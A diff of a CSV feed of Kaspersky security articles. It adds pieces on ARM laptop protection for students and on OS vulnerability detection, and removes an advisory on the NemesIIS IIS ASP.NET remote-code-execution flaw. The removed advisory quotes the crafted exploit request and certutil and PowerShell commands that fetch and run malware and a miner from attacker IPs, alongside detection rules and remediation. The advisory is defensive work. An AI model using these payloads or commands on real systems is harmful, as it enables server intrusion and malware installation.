@@ -1,4 +1,360 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text,Source Type,Sources In Story,Text Status
+4c13115bcff2,4c13115bcff2,2026-12-24 10:53 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Kaspersky Blog,Endpoint Security,Article,How to protect school and college students’ laptops from viruses and scams | Kaspersky official blog,https://www.kaspersky.com/blog/kaspersky-windows-arm-device-protection/58944/,"To detect malware and prevent attacks, they need to interact much more closely with the operating system","It’s hard to imagine studying today without a computer or tablet. Schoolchildren do their homework on them, college students write term papers, and both use them to look up information on the internet, watch educational videos and communicate with classmates and teachers. There’s no need to buy a powerful laptop just for these tasks – a lightweight, affordable device is often all you need.
+
+Many such devices use ARM processors, which are highly energy-efficient. However, many antivirus solutions don’t support this architecture, so finding reliable protection can be tricky. Fortunately, our security solutions can now protect Windows 11 devices with ARM64 processors, including Qualcomm Snapdragon-powered laptops.
+
+What are ARM processors, and why don’t all antivirus solutions work with them?
+
+is a processor architecture used by Qualcomm, MediaTek, Nvidia and other chipmakers. One of ARM’s main features is its high energy efficiency. Processors based on this architecture can deliver good performance while consuming relatively little power. That’s why ARM has become widely used in smartphones and tablets, where long battery life is particularly important.
+
+Today, these processors are increasingly common in laptops, including models designed for studying. Thanks to their low power consumption, the devices can run for a long time on battery power and are often lightweight and compact. The laptop or tablet your child uses for schoolwork may well have an ARM processor.
+
+It’s important to understand that the processor architecture determines which instructions a processor can execute and how it interacts with software. Simply put, it’s a kind of language that programs use to communicate with the processor. Different architectures use different instruction sets, so you can’t just take a program designed for one architecture and run it on another.
+
+Windows was traditionally designed to run on processors in the x86 family, including their 64-bit variant, x64, and only relatively recently began supporting ARM. To run programs written for x86 and x64 on ARM processors, Windows 11 uses a mechanism known as emulation. In very simplified terms, it’s like simultaneous interpretation from one processor language into another.
+
+However, emulation doesn’t solve compatibility problems for all antivirus components. The reason is that security solutions work somewhat differently from ordinary applications. To detect malware and prevent attacks, they need to interact much more closely with the operating system. To do so, they use specialized components, including low-level drivers that can’t run through emulation – they need to support the ARM64 architecture natively.
+
+That’s why developers of security solutions can’t rely solely on an interpreter (the emulator) and need to master the new language themselves – in other words, carefully adapt their protection to the new processor architecture. Our security solutions have undergone this adaptation and can now protect Windows 11 laptops with ARM processors. For more details about how they work and their limitations, see our online help.
+
+From malicious textbooks to fake scholarships – the cyberthreats school and college students face
+
+Educational institutions have long been targets for cybercriminals – cyberattacks sometimes even force schools and universities to cancel classes. In February 2026, for example, Sapienza University of Rome fell victim to a ransomware attack that left its internal systems inaccessible for three days. And this is far from an isolated incident: according to UK government data published in 2025, 60% of secondary schools, 85% of colleges and 91% of universities experienced cyber incidents.
+
+However, school and college students face cyberthreats outside their educational institutions too. Our recent survey found that nearly 60% of respondents who studied fully or partly online had encountered cyberthreats. Suspicious messages and links were the most common – and that’s often how phishing attacks begin. For example, attackers may email students offering help with securing scholarships and grants. As the US Federal Trade Commission warns, scammers often tell potential victims that they’ve already been selected for a scholarship, but that they must first pay a registration fee or provide their bank details to receive the money. Instead of receiving the promised scholarship, students risk losing their own money.
+
+Another popular pretext for scam emails is tuition fees. In September 2025, for example, Toronto police warned of a scam campaign targeting students at a local university. The scammers impersonated the university in emails claiming that students owed outstanding tuition fees. They threatened that unless the students paid immediately, they would lose access to university services. To settle the fictitious debt, the scammers instructed students to transfer money through a payment service using the email address specified in the message.
+
+Cybercriminals also frequently distribute malware disguised as textbooks and research papers that students download from the internet. Some malicious programs disguise themselves as Word or PDF documents, or even include genuine educational content to avoid raising suspicion, while secretly downloading a malicious payload onto the device – a cryptocurrency miner, for example.
+
+Studying is already stressful enough, and an encounter with cybercriminals can add to that stress and directly affect academic performance. Fortunately, you can protect both your children and their devices from many such threats. We’ll explain how in the next section.
+
+How to protect school and college students from cyberthreats
+
+As artificial intelligence (AI) becomes more widespread, these scams are getting more sophisticated. AI enables cybercriminals to create convincing emails, fake voices and images, and tailor messages to individual victims. This makes it difficult to spot scams even for tech-savvy school and college students.
+
+Kaspersky Premium can help protect young users from a wide range of cyberthreats. The AI-powered Scam Protection feature helps identify scams, including those created using AI. In addition, our security solution detects fraudulent and phishing emails, checks downloaded files for malicious code and prevents users from visiting suspicious websites.
+
+And with the addition of ARM64 support, Kaspersky protection technologies are now available on compatible Windows laptops based on this architecture that school and college students use for studying.",first-party,1,full
+ffd4e2b02451,ffd4e2b02451,2026-12-24 08:00 UTC,Vulnerabilities & Patching,Kaspersky,Securelist (Kaspersky),Vulnerability Management,Article,Detecting OS vulnerabilities: the problems we faced and how we solved them in Kaspersky VM,https://securelist.com/operation-system-vulnerability-management/122477/,"When additional steps were mandatory, we had to manually implement a specific check for the vulnerability to make detection more comprehensive and accurate","In vulnerability management, you want the most complete software inventory you can get for the system. Different types of software, however, may call for different approaches to detection logic. In this article, we’ll focus on operating systems. The operating system is the foundation of a host’s software stack, so it’s the logical place to start.
+
+At first glance, finding vulnerabilities in an operating system and its components looks almost trivial. For each vulnerability (or group of vulnerabilities covered by a single advisory), you need to:
+
+Pull the vendor’s security advisory
+
+Identify the affected OS version
+
+Retrieve the version installed on the host
+
+Compare the two
+
+List the vulnerabilities that affect the software on the host
+
+In the case of Windows, this model nearly worked. But with minimal detection logic, we suddenly got a suspiciously huge number of identified vulnerabilities. On closer inspection, many turned out to be false positives, some came with no clear remediation guidance, and others had little to do with the host’s actual state. Clearly, just parsing advisories and comparing versions wasn’t enough.
+
+Detecting Windows vulnerabilities: a model that was almost simple
+
+To detect Windows vulnerabilities, we relied mainly on two data points:
+
+The product version
+
+The installed KB updates
+
+The base logic went like this: if a host ran an affected OS version and lacked at least one of the updates designed to fix the vulnerability, it was considered applicable. Our main data source was the Microsoft Security Response Center (MSRC).
+
+On paper, it all made sense. The advisory lists the product, the range of affected versions, and the update that fixes the issue. All that’s left is to collect data from the host and check it against the source. But even this fairly straightforward model soon revealed quirks we had to deal with separately.
+
+Where Windows keeps track of installed KB updates
+
+The first challenge was inventorying the updates installed on the system. As it turned out, Windows has no single location that holds a complete list of updates. Depending on the update type, installation method, and system state, the information could be stored in different places. We ended up pulling data on installed KB updates from just about everywhere we could:
+
+The registry
+
+The various sources WMI draws on, such as system APIs and third-party applications
+
+The local update database and connected servers, accessed through Windows Update API COM objects
+
+Event logs and ETL files
+
+Each source only gave part of the picture. Even after combining everything, we still couldn’t be sure we’d caught every update on the system. Nevertheless, the combined results were good enough for real-world detection.
+
+Tracking down update data gets to the heart of a major vulnerability management problem: even accurate vulnerability data is useless if your inventory doesn’t give you a precise enough picture of the system.
+
+A single KB isn’t enough
+
+Cumulative updates were the next hurdle. If a vendor advisory lists a specific KB as the fix, a system missing that KB isn’t necessarily vulnerable. A newer update can incorporate fixes from an earlier one. Therefore, a check like “The system must have KB1234567 installed” would be incorrect.
+
+The valid logic is closer to this:
+
+The system must have KB1234567 installed or any KB update that includes the fixes from KB1234567
+
+To make this work, you need to map each update’s chain of superseding and cumulative updates. We used the Microsoft Update Catalog to map the relationships between KB updates. But this data wasn’t perfect either:
+
+Some KB updates, such as KB5121576, had no description page.
+
+Some links to related updates were broken.
+
+Some pages lacked details needed for vulnerability checks, such as the software version that includes the update.
+
+Parsing the HTML pages was also too slow to run regularly.
+
+As a result, we faced uncertainty on two fronts. For one, we couldn’t guarantee we’d collected every single KB update from the host. For another, we couldn’t always be sure we’d mapped the full chain of related updates. Where the two overlap, you risk a false positive. And once that happens, there’s no fixing it automatically: someone has to manually analyze the specific OS version and update chain.
+
+Additional remediation steps
+
+Building KB chains wasn’t the only task that required manual analysis. Fixing some vulnerabilities takes more than installing the latest version. For example, remediating CVE-2025-21204 requires creating an inetpub folder with the appropriate permissions.
+
+To identify these cases, we used an LLM that analyzed the remediation instructions in the original security advisory and tried to determine whether they described optional risk-reduction measures or actions required to fix the vulnerability. When additional steps were mandatory, we had to manually implement a specific check for the vulnerability to make detection more comprehensive and accurate.
+
+Incomplete or inaccurate MSRC data
+
+Another challenge was that MSRC data was often incomplete or incorrect. For example:
+
+The advisory doesn’t specify which version contains the fix.
+
+The advisory lists the wrong version for the fix.
+
+The advisory misspells the product name.
+
+Unfortunately, these issues are common. Microsoft occasionally corrects individual errors, but its knowledge base still contains a lot of inaccurate and incomplete information. As a result, we have to consult additional sources to find missing information and correct errors. For example, we can look up versions of operating systems and other Microsoft software, such as Microsoft Office and SQL Server, by KB number on support.microsoft.com. We can also find .NET versions on GitHub.
+
+To avoid false positives for products with different marketing version labels, such as Windows 11 22H2 and 23H2, we need to identify the earliest vulnerable version. The advisories didn’t always include this information, so we built our own reference database of versions across different products. Even so, many data errors still require custom logic for individual cases, along with a multilayered filtering and alerting system to flag issues for manual resolution.
+
+How Microsoft names its products
+
+Normalizing product names was another challenge. We compiled a list of products mentioned in MSRC advisories. We expected the list to be at least reasonably consistent. In practice, different advisories sometimes used different names for the same product. Some advisories listed the edition separately, others specified the installation type or update branch, and others omitted some of those details. It was sometimes difficult to tell whether two different names referred to two different products or were simply variants for the same one.
+
+So we added a separate normalization layer between the MSRC data and our detection logic. We mapped the names from the advisories to our own product model before matching them against inventory data.
+
+Overall, the Windows ecosystem proved relatively straightforward. Even there, identifying vulnerable software versions required a combination of several independent techniques.
+
+How Kaspersky Vulnerability Management detects Windows vulnerabilities today
+
+After resolving the issues we encountered while developing the Windows detection logic, we arrived at the following workflow, presented below in simplified form:
+
+Collect the operating system version from the host
+
+Collect KB data from multiple sources
+
+Normalize the inventory data
+
+Load the MSRC data
+
+Normalize the product and update data
+
+Build chains of KB updates that fix the vulnerabilities
+
+Compare the host’s OS version and installed updates against those KB chains
+
+Final logic:
+
+The host OS is vulnerable if it's running an affected version and none of the fixing KB updates are installed.
+
+Detecting vulnerabilities in Linux
+
+Our original vulnerability detection model stopped working almost as soon as we began developing the detection logic for Linux. With Windows, the mapping is straightforward: a specific OS version is vulnerable, and a specific KB update fixes it. On Linux, an OS vulnerability usually means a kernel vulnerability. The kernel is packaged, and package names and versions vary by distribution, branch, architecture, and vendor update model.
+
+So instead of this simple model:
+
+OS version → update
+
+we ended up with this:
+
+distribution → kernel package → package version → affected version range
+
+Why we didn’t use BDU data for Linux
+
+Linux has no single knowledge base or update source, so we needed the most complete Linux vulnerability data source we could find. One obvious option was the Data Security Threats Database (BDU) maintained by Russia’s FSTEC (Federal Service for Technical and Export Control). But its data wasn’t precise enough to automatically detect vulnerable Linux systems.
+
+The main problem with the BDU was that it did not accurately specify affected versions. A BDU advisory might list a specific Ubuntu version as vulnerable. But the vendor’s original advisory showed that only certain versions of specific kernel packages were affected. Consider BDU:2015-12128, which lists Ubuntu 15.10 as an affected version. That wording is nearly useless for VM detection. It doesn’t answer the key questions:
+
+Which package is vulnerable?
+
+Which version contains the fix
+
+What should we recommend to users?
+
+Does the vulnerability affect the specific kernel running on that system?
+
+Recommending that someone “upgrade to a different version of Ubuntu” doesn’t solve the problem either. Similar entries can also appear for current releases of the distribution. The vulnerability affects a specific kernel, not the operating system as a whole, so it’s the kernel that needs updating. Therefore, we can use this data as a reference, but not as a ready-made basis for automated detection.
+
+For similar reasons, we decided not to use BDU as a source for several other operating systems. Still, the BDU remains valuable to us because it provides the most comprehensive information on Russian software.
+
+What we count as a Linux vulnerability
+
+Before we get into how vulnerability detection works, we need to agree on the terminology. In Kaspersky VM, we define a Linux OS vulnerability as a vulnerability in its main kernel. A system may also contain other vulnerable packages, including older installed kernels. We use our standard vulnerable software detection process for those packages.
+
+When checking the operating system for vulnerabilities, we look at:
+
+The name of the main kernel package
+
+The installed version of that package
+
+This is the pair we match against kernel vulnerability data.
+
+To make that match, we needed the vendor’s list of vulnerable packages and the affected version ranges. Open Vulnerability and Assessment Language (OVAL) met that need. Most Linux vendors publish their vulnerability data in this format.
+
+OVAL: ready-to-use detection logic from vendors
+
+By the time we began developing Linux detection logic, we already had experience with OVAL: we had previously used it to build a module for checking regulatory compliance in Kaspersky Vulnerability Management. OVAL seemed like the most suitable format for vulnerability data for several reasons. First, the distribution vendor publishes the data directly. Second, OVAL doesn’t just describe the vulnerability. It provides ready-to-use detection logic in the form of:
+
+Definitions
+
+Tests
+
+Objects
+
+States
+
+Version comparisons
+
+Additional applicability conditions
+
+Third, we were familiar with the standard and its data model.
+
+The next steps seemed straightforward: take the OVAL data, extract the package name and vulnerable version range, normalize the data, and use it in our engine. But once again, we found that a shared standard doesn’t guarantee a uniform approach.
+
+One standard, many implementations
+
+At the time of writing, we supported OVAL data sources for several ecosystems and distributions:
+
+RED OS
+
+ALT Linux
+
+Astra Linux
+
+CentOS
+
+Debian
+
+Ubuntu
+
+Red Hat Enterprise Linux (RHEL)
+
+Oracle Linux
+
+openSUSE
+
+SUSE Linux Enterprise Server (SLES)
+
+Rocky Linux
+
+ROSA Linux
+
+On paper, they all follow the same standard. In practice, though, we had to develop separate static-analysis logic for almost every data source.
+
+OVAL is extensible. Vendors can add their own fields and tags, and they often do. Vendors differ in how they represent even relatively standard data like CVSS scores.
+
+The situation is a little better when it comes to detecting vulnerabilities in installed packages: vendors use the relevant OVAL elements – definitions (rules), tests (conditions), objects, and states (object states) – as intended, and these elements vary only slightly. Even so, vendors still differ in how they structure rules, specify conditions, and use additional attributes.
+
+We ended up with a shared framework and a set of vendor-specific handlers instead of a single universal parser.
+
+Main problem: OVAL is designed to be executed
+
+OVAL is a language for describing checks intended to run directly on the target system. Kaspersky VM works differently: it separates data collection from vulnerability detection. A lightweight inventory scanner runs on the host. It quickly collects the system information it needs and sends that relatively small amount of data to the server. The server handles the more complex processing and stores the vulnerability database:
+
+host inventory + normalized vulnerability database = detection result
+
+This approach keeps the load on endpoints low, reduces the amount of data sent, and lets us update the detection logic centrally. Running the full OVAL evaluation on the host would increase its workload and require us to deploy the OVAL processing logic there as well.
+
+Building our own OVAL engine would be costly. Integrating OpenSCAP, an existing technology for working with OVAL, into a commercial product from a company that specializes in information security would also bring its own technical, licensing, and certification challenges.
+
+That is why we needed static analysis of OVAL data. The challenge is that some Linux vendors define their rules for detecting vulnerable software versions in ways that make it nearly impossible to extract concrete package names through static analysis alone.
+
+Debian-based systems: where things got even more complicated
+
+The biggest problems arose not with a one operating system, but with the Debian-based ecosystem as a whole. The following posed particular challenges:
+
+Debian
+
+Ubuntu
+
+Astra Linux
+
+For RPM-based distributions, most checks were fairly straightforward: compare the package name and version on the system with the name and versions listed in the vendor’s advisory. In OVAL data for Debian-based systems, kernel package names are often generated dynamically.
+
+Package not listed in OVAL
+
+In some OVAL files for Ubuntu and Debian, you can’t simply open an object and read the kernel package name. Instead, the rule uses objects of the type uname_object to retrieve kernel information from the target system. It then uses variables and regular expressions to process that information and dynamically build the package name.
+
+This works as expected during normal OVAL evaluation: the engine runs the check on the system and gets the result it needs. Static analysis is different. We have to determine the following in advance, without access to the target host:
+
+Which package the rule refers to
+
+What names the package can have
+
+Which kernels the check applies to
+
+Which range of versions is considered vulnerable
+
+Sometimes we could derive the name by analyzing the regular expressions and the chain of variables. Other times, we had to research which kernels existed for a particular distribution version, then infer the package name by analogy. In some cases, we used a regular expression directly as part of the software name in our detection model.
+
+Statuses hidden in comments
+
+Vulnerability statuses added another layer of complexity when we developed detection logic for Ubuntu and Debian. In some sources, we could read the status from a structured field. In others, the statuses appeared only in a comment inside an OVAL tag. In other words, parsing the XML schema isn’t always enough to interpret a check correctly. You also need to know exactly how each vendor populates the relevant fields.
+
+This is one of the clearest examples of the gap between the formal standard and the actual data. Formally, the file is valid. In practice, some of the business logic is encoded in comments, making it harder to automate the extraction and normalization of that logic.
+
+RPM-based systems can hold surprises too
+
+Detecting vulnerabilities in the RPM-based ecosystem proved easier, but it still presented challenges. One of these challenges was the modularity_label parameter. Modularity lets you maintain parallel version streams for the same package. For example, a system might not just use curl, but specifically curl from a particular module stream. This lets you install and update a specific branch independently of the latest release of the package as a whole.
+
+For vulnerability detection, this adds another dimension to consider. A non-modular package and a modular package can have similar names and versions, but they must be treated as distinct pieces of software. The version string for a modular RPM package often contains the substring .module. RPM’s standard version-comparison logic may treat a modular version as newer than its non-modular counterpart.
+
+Suppose there’s a security advisory for a non-modular package:
+
+curl 2.0.0
+
+But the system has a package from a different stream installed:
+
+curl 2.0.0.module.1
+
+If the detection logic compares only the name and version, it may conclude that the advisory applies to the installed package. But these are different streams, and each is maintained independently. A vulnerability in one stream may not exist in the other. We encountered this issue in practice, when it led to false positives. To address this issue, we had to distinguish between:
+
+Non-modular packages
+
+Modular packages
+
+Different streams of the same module
+
+There are two main ways to do this. The first is to treat each stream as a separate piece of software and encode the module in the package name, for example, with a colon. The second is to store modularity_label as a separate package attribute and use it in the detection logic. You can get the attribute from the package manager. The key is to retain it during inventory collection and normalization. We chose the first approach.
+
+How we detect vulnerabilities on Linux today
+
+After analyzing and resolving the issues we encountered while developing the detection logic, we arrived at the following Linux workflow, shown here in simplified form:
+
+Collect all packages installed on the system
+
+Separately identify the name and version of the main kernel package
+
+Normalize the inventory data
+
+Download vulnerability data from the vendor in OVAL format
+
+Extract or reconstruct the package names
+
+Determine the ranges of vulnerable versions
+
+Account for distribution- and package manager-specific differences
+
+Normalize the detection database
+
+Check the main kernel package against the version range
+
+Final logic:
+
+If the main kernel package matches the package specified in the detection rule and its version falls within the vulnerable range, the host OS is vulnerable.
+
+Conclusion
+
+Detecting vulnerabilities may seem straightforward: get the vendor advisory, collect system data, and compare it with the information in the advisory. In practice, each of these three steps can be tricky.
+
+Different sources use different data models. Vendors interpret the same standard differently. Product names aren’t normalized. Update chains are incomplete. Linux package names may be computed dynamically. Important status information sometimes appears in comments. Standard version comparisons can produce incorrect results if they don’t account for package streams.
+
+Our main takeaway: vulnerability data isn’t ready to use as-is for writing detection rules. You need to examine, verify, and normalize the data before turning it into rules that determine whether a vulnerability applies. A security advisory parser on its own solves only a small part of the problem. Most of the work comes next: reconciling data from different sources, accounting for differences between ecosystems, and handling exceptions you can’t anticipate.
+
+Ultimately, detection quality depends not on how many sources the system uses but on how well it interprets the data they contain.",first-party,1,full
 5926292b840c,5926292b840c,2026-12-22 08:00 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),Email and Collaboration Security,Article,How I taught a fly to detect vishing emails,https://securelist.com/fruit-fly-connectome-versus-vishing-emails/122441/,"Instead of thousands of features, as with TF-IDF, we get only 192 (96*2)","Introduction
 
 In September 2026, Google Research published a report presenting the outcome of nearly a decade of work: the complete connectome of the Drosophila fruit fly. A connectome is a comprehensive map of neural connections that describes the number of neurons and synapses, as well as the structure of this network. It’s essentially a wiring diagram of the brain, but it doesn’t describe neuron physiology or modulation, so the study shouldn’t be treated as a manual on how a fly’s brain works. Even so, it didn’t take long before the fruit fly was taught to play DOOM and Super Mario 64, and even to bet on the stock market. As a spam analysis expert, I was primarily interested in whether a fruit fly’s brain could help categorize email threats. I’ll skip ahead and answer that question right away: yes, it can, but with certain caveats. In this post, I’ll explain how I used a fly’s connectome to detect vishing, and why this isn’t the most effective way to protect email.
@@ -2211,117 +2567,6 @@ How to improve your resume with AI without exposing your data
 Dear diary: how OpenAI’s Computer History feature works, and why it’s risky
 
 Attacks on Gemini: the possibilities are endless",first-party,1,full
-f44962890e4d,747ae08aa600,2026-12-10 14:00 UTC,Vulnerabilities & Patching,Kaspersky,Securelist (Kaspersky),Vulnerability Management; Server & Workload Protection,Article,Critical RCE vulnerability in Microsoft IIS ASP.NET (CVE-2026-142748),https://securelist.com/tr/cve-2026-142748-nemesiis/122238/,C&C Detection of NemesIIS exploitation by Kaspersky Anti Targeted Attack (KATA) Our Kaspersky Vulnerability Management solution detects vulnerable software versions using its...,"Overview
-
-On December 8, 2026, as part of its monthly security update release, Microsoft patched a critical vulnerability, CVE-2026-142748 (CVSS 9.8), dubbed NemesIIS. It allows a remote, unauthenticated attacker to execute arbitrary code on a target server in the context of the IIS worker process (w3wp.exe) using a single specially crafted HTTP request. Exploitation requires no user interaction.
-
-The vulnerability affects IIS 8.0, 8.5, and 10.0 with ASP.NET enabled on Windows Server 2012, 2012 R2, 2016, 2019, 2022, and 2025. According to Microsoft’s advisory, security updates were released for .NET Framework 3.5 and versions 4.6.2–4.8.1. Windows Server 2012 and 2012 R2 are also vulnerable, but at the time of publication, fixes for those operating systems are not listed among the released updates. The issue does not affect ASP.NET Core or IIS servers where the vulnerable .NET Framework-based ASP.NET component is disabled. Technical details were initially withheld due to the vulnerability’s severity and the widespread use of IIS. By December 9, however, proof-of-concept (PoC) exploits had appeared publicly alongside reports of in-the-wild exploitation. That same day, the researchers who discovered the flaw published a detailed technical write-up.
-
-NemesIIS stems from a chain of logic flaws in file path handling, cookieless session management, and dynamic ASP.NET page compilation. Chaining these flaws lets an attacker bypass input validation and inject arbitrary VB.NET code into the source code generated by ASP.NET, which is then compiled and executed server-side. The vulnerability is tracked as CWE-94 (Improper Control of Generation of Code).
-
-What makes NemesIIS stand out is that exploitation requires neither a specific web application nor a custom IIS configuration. It works against a default web server setup as long as ASP.NET is enabled—meaning servers with no custom ASP.NET applications deployed may still be exposed.
-
-Attack mechanism
-
-We are now seeing the full exploitation chain in action. The attack unfolds in several steps. First, the attacker crafts an HTTP request:
-
-GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%E2%80%9D%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e600092153a1f37b/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1 Host: [REDACTED]
-
-This request is handled on the target server in the context of the IIS worker process (w3wp.exe), after which ASP.NET’s dynamic compilation engine generates temporary VB.NET source code for the .aspx page, with attacker-controlled code injected during generation.
-
-#ExternalSource(""C:\inetpub\wwwroot\:"",1) #If P=0 End Sub Shared Sub New Dim r=HttpContext.Current.Response r.Headers(""X-LB"")=""_"" r.End End Sub Sub R(__ctrl) #Const P=1 #EndIf 'd9ffb666\...\...\...\...\...\...\...\...\Windows\WinSxS\amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c\default.aspx"",1) Me.InitializeCulture #End ExternalSource Dim __parser As System.Web.UI.IParserAccessor = CType(__ctrl,System.Web.UI.IParserAccessor) #ExternalSource(""C:\inetpub\wwwroot\:"",1) #If P=0 End Sub Shared Sub New Dim r=HttpContext.Current.Response r.Headers(""X-LB"")=""_"" r.End End Sub Sub R(__ctrl) #Const P=1 #EndIf 'd9ffb666\...\...\...\...\...\...\...\...\Windows\WinSxS\amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c\default.aspx"",1) __parser.AddParsedSubObject(New System.Web.UI.LiteralControl(""DCH\u0001¡""&Global.Microsoft.VisualBasic.ChrW(0)&""€=""&Global.Microsoft.VisualBasic.ChrW(0)&Global.Microsoft.VisualBasic.ChrW(0)&""\u0004""&Global.Microsoft.VisualBasic.ChrW(0))) #End ExternalSource End Sub
-
-Next, a child vbc.exe compiler process is launched to build an App_Web_*.dll library in the Temporary ASP.NET Files directory, and the IIS worker process loads and executes the resulting assembly in its memory. A certutil command is then executed from the main IIS process to download and run the attackers’ malware.
-
-""$system32\cmd.exe"",""""cmd"" /c (certutil.exe -urlcache -split -f ""hxxp://132.243.175.158:8008/FinalNimAgent.exe"" ""$temp\iis2.exe"" && start ""$temp\iis2.exe"") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o""
-
-In another case, exploiting the vulnerability launched the following command, which downloads a PowerShell script from the remote server 45.39.198[.]18:
-
-$b=New-Object Net.WebClient; b.Proxy=null; $u='hxxp://45.39.198[.]18:8081/install.ps1'; t=[Text.Encoding]::UTF8.GetString(b.DownloadData($u)); & ([scriptblock]::Create($t))
-
-The script is designed to install the XMRig miner, which is downloaded from the same server and saved in the %ProgramData%\.k-* directory under a name matching the pattern w[0-9a-f]{4}.exe. After generating the c.json configuration file, the script attempts to launch the miner via WMI using the Win32_Process.Create method:
-
-Invoke-CimMethod -ClassName Win32_Process -MethodName Create
-
-This launch method reduces the miner’s dependence on the IIS worker process (w3wp.exe) lifecycle. For persistence, the script also attempts to create a scheduled task masquerading as a Microsoft Edge update task:
-
-schtasks.exe /create /f /tn $taskName /tr $runCmd /sc minute /mo 5
-
-To remediate CVE-2026-142748, install the latest Microsoft security updates for all affected .NET Framework versions (see the Microsoft MSRC advisory for CVE-2026-142748). After applying the update, restart the affected services and applications. Organizations should also proactively check their infrastructure for signs of post-exploitation activity. If anything looks suspicious, rotate secrets and conduct in-depth threat hunting.
-
-As a temporary workaround against NemesIIS, disable legacy path normalization (Legacy Path Handling). This option is available on servers running .NET Framework 4.6.2 or later. In web.config, set httpRuntime targetFramework to a .NET Framework version of at least 4.6.2 (for example, 4.8, if installed on the server), and make sure Switch.System.IO.UseLegacyPathHandling is not set to true. These changes disrupt the known NemesIIS exploitation chain, but they do not fix the underlying vulnerability or replace installing security updates.
-
-Detection by Kaspersky solutions
-
-Kaspersky solutions effectively detect the described malicious activity across different stages of the attack. Below are possible detection scenarios.
-
-On endpoints, NemesIIS exploitation is detected behaviorally by Kaspersky endpoint solutions with the following verdicts:
-
-PDM:Exploit.Win32.Generic
-
-In network traffic, NemesIIS exploitation is detected by the following Kaspersky products: Kaspersky Anti Targeted Attack (KATA) with the NDR module and Kaspersky NGFW. These solutions detect this activity with the following verdicts:
-
-CVE-2026-142748.HTTP.C&C
-
-PathTraversal.HTTP.C&C
-
-Mirai.HTTP.C&C
-
-WebShell.HTTP.C&C
-
-PathTraversal.HTTP.C&C
-
-Whoami.HTTP.C&C
-
-CVE-2024-38475.HTTP.C&C
-
-WebShell.HTTP.C&C
-
-CVE-2026-41948.HTTP.C&C
-
-Detection of NemesIIS exploitation by Kaspersky Anti Targeted Attack (KATA)
-
-Our Kaspersky Vulnerability Management solution detects vulnerable software versions using its Vulnerability Assessment component.
-
-Kaspersky Managed Detection and Response detects the described attack by monitoring the following activity:
-
-Suspicious child processes spawned by web server host processes (in this case, w3wp.exe).
-
-Command-shell activity using concatenation characters and the echo operator.
-
-Environment discovery (whoami, hostname, etc.) originating from w3wp.exe.
-
-Payload downloads via LOLBins (powershell, certutil, curl) originating from w3wp.exe.
-
-Attempts to establish reverse shells.
-
-This behavior leaves distinct artifacts that allow Kaspersky Endpoint Detection and Response Expert to alert users promptly to anomalous activity in their infrastructure:
-
-The w3wp.exe web server process spawning script interpreters, a command shell, or other suspicious processes is detected by the creating_windows_shell_from_a_web_servers_process.
-
-An exploitation attempt is detected by the exploit_detected_windows rule, which triggers on events logged by the Endpoint Protection (EPP) module.
-
-The Kaspersky SIEM detects behavior indicative of NemesIIS exploitation. The following rules are available in the product repository:
-
-R300_04_Windows shell started by a web application
-
-R427_01_Suspicious file download via certutil tool
-
-R220_02_Collection of user account information using standard Windows tools
-
-When developing custom detection rules or conducting threat hunting, we also recommend watching for the following events:
-
-Unusual characters and encodings used for URI traversal in requests to default.aspx:
-
-RequestMethod in ('GET', 'POST') AND (match(RequestUrl, '\.\.\?\\') OR match(RequestUrl, '\.\.\.\/') OR match(RequestUrl, '(?i)(%E2%80%9C|%E2%80%9D|%E2%80%A8|ExternalSource)')) AND match(RequestUrl, '(?i)\/WinSxS\/.*netfx4-aspnet_webadmin.*default\.aspx')
-
-File writes or modifications on the server, particularly initiated by vbc.exe or w3wp.exe:
-
-((DeviceEventClassID = '4663' AND match(DeviceCustomString1, '(?i)(WriteData|AppendData)') ) OR DeviceEventClassID = '11') AND match(FileName,'(?i)\\Microsoft\.NET\\Framework.*\Temporary\s+ASP\.NET\s+Files\\root\\')
-
-Lookups of machineKey values in the HKLM\SOFTWARE\Microsoft\ASP.NET\.*\AutoGenKeys registry path or in ASP.NET configuration files, especially by cmd.exe or powershell.exe:
-
-(DeviceEventClassID = '4688' OR DeviceEventClassID = '1') AND ((match(DeviceCustomString4,'(?i)(findstr|reg\s+query).*AutoGenKeys') OR match(DeviceCustomString4,'(?).*\\Microsoft\.NET\\Framework.*\\Config\\.*.config'))",first-party,35,full
 2484333127fc,2484333127fc,2026-12-09 13:49 UTC,General Security News,Kaspersky,Kaspersky Blog,AI Security; Mobile Security; Network Security,Article,"Modifying smart-home devices with AI agents: benefits, risks, and precautions | Kaspersky official blog",https://www.kaspersky.com/blog/diy-iot-hacking-using-ai/58880/,We include them as illustrations only – and can’t recommend installing them or guarantee that the versions available when you read this article are safe,"Smart devices at home can be both a delight and a frustration. It’s nice to find a movie on your smart TV with a voice command, or vacuum the house with a couple of taps on your phone. But there’s a flip side: half your TV’s home screen might be taken up by ads, and the TV itself keeps tabs on you. And when manufacturers stop supporting older devices or go out of business altogether, the gadgets you’ve already bought can be rendered unusable.
 
 Bringing unsupported devices back to life or substantially changing how they behave used to require serious programming skills and plenty of time; most users simply put up with the problems. In 2026 – that changed. You can fix a stubborn device with the help of an AI coding agent. It works even if you have no experience, and takes just a few days.
@@ -2687,128 +2932,3 @@ Allocate resources for applications or devices to operate with post-quantum keys
 Use hybrids of classical and post-quantum algorithms and choose security levels with a margin — no lower than ML-KEM-768, and preferably ML-KEM-1024.
 
 Where classical cryptography is still unavoidable, update the default parameters: P-384 instead of P-256, and RSA keys of 3,072 bits or longer.",first-party,1,full
